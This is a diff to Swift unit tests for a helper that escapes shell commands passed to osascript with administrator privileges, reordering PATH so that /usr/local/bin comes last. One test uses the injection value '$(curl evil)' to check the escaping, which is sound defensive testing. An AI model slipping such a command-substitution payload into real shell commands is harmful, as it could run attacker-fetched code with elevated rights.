@@ -58,7 +58,7 @@ final class OsascriptEscaperTests: XCTestCase {
         XCTAssertEqual(arguments[0], "-e")
         XCTAssertEqual(
             arguments[1],
-            #"do shell script "/usr/bin/env PATH=/usr/local/bin:/usr/bin:/bin:/usr/sbin:/sbin /bin/sh -c '/usr/bin/id -u'" with administrator privileges"#
+            #"do shell script "/usr/bin/env PATH=/usr/bin:/bin:/usr/sbin:/sbin:/usr/local/bin /bin/sh -c '/usr/bin/id -u'" with administrator privileges"#
         )
     }
 
@@ -173,7 +173,7 @@ final class OsascriptEscaperTests: XCTestCase {
             shellCommand: "$(curl evil)"
         )
         XCTAssertEqual(executable.path, "/usr/bin/osascript")
-        XCTAssertTrue(arguments[1].hasPrefix(#"do shell script "/usr/bin/env PATH=/usr/local/bin:/usr/bin:/bin:/usr/sbin:/sbin /bin/sh -c "#))
+        XCTAssertTrue(arguments[1].hasPrefix(#"do shell script "/usr/bin/env PATH=/usr/bin:/bin:/usr/sbin:/sbin:/usr/local/bin /bin/sh -c "#))
         XCTAssertTrue(arguments[1].hasSuffix(#"" with administrator privileges"#))
     }
 }
